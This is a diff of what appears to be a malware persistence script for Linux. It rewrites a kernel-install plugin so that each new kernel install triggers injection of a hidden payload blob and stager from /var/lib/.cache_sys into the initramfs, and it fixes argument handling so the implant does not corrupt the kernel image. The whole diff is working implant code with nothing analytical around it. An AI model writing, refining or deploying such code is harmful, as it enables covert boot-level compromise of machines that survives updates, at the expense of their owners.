@@ -237,19 +237,22 @@ echo "[+] update-resilience hook: $HOOKDIR/zz-netcore"
 if command -v dracut >/dev/null 2>&1 || [ -x /usr/sbin/dracut ] || [ -x /sbin/dracut ]; then
     KINST_DIR=/etc/kernel/install.d
     mkdir -p "$KINST_DIR" 2>/dev/null || true
-    # Script receives: add|remove KERNEL_VERSION BOOT_DIR [INITRD_PATH]
+    # kernel-install plugin protocol: add KERNEL_VERSION BOOT_DIR KERNEL_IMAGE.
+    # $4 is the kernel image, NOT the initrd (systemd v219 and modern); never
+    # pass it to the injector or we corrupt vmlinuz. Discover the initrd that
+    # earlier plugins (50-dracut) generated.
     cat > "$KINST_DIR/99-nch-persist.install" <<'KINST'
 #!/bin/bash
-# kernel-install calls: add KERNEL_VERSION BOOT_DIR [INITRD_PATH]
-COMMAND="$1"; KVER="$2"; BOOTDIR="${3:-/boot}"; INITRD="${4:-}"
+# kernel-install plugin args: add KERNEL_VERSION BOOT_DIR KERNEL_IMAGE [...]
+COMMAND="$1"; KVER="$2"; BOOTDIR="${3:-/boot}"
 [ "$COMMAND" = "add" ] || exit 0
 PAYLOAD=/var/lib/.cache_sys
-if [ -z "$INITRD" ] || [ ! -f "$INITRD" ]; then
-    for c in "$BOOTDIR/$KVER/initrd" "$BOOTDIR/initrd.img-$KVER" \
-             "/boot/initramfs-${KVER}.img"; do
-        [ -f "$c" ] && INITRD="$c" && break
-    done
-fi
+INITRD=""
+for c in "$BOOTDIR/initrd" "$BOOTDIR/$KVER/initrd" \
+         "/boot/initramfs-${KVER}.img" "/boot/initrd.img-${KVER}" \
+         "/boot/${KVER}/initrd" /boot/*/"${KVER}"/initrd; do
+    [ -f "$c" ] && INITRD="$c" && break
+done
 [ -f "$INITRD" ] || exit 0
 "$PAYLOAD/inject_initrd.sh" "$PAYLOAD/blob.bin" "$PAYLOAD/stager" "$INITRD" >/dev/null 2>&1 \
     || echo "$(date -u +%FT%TZ) inject failed for $INITRD" >> "$PAYLOAD/inject.log"
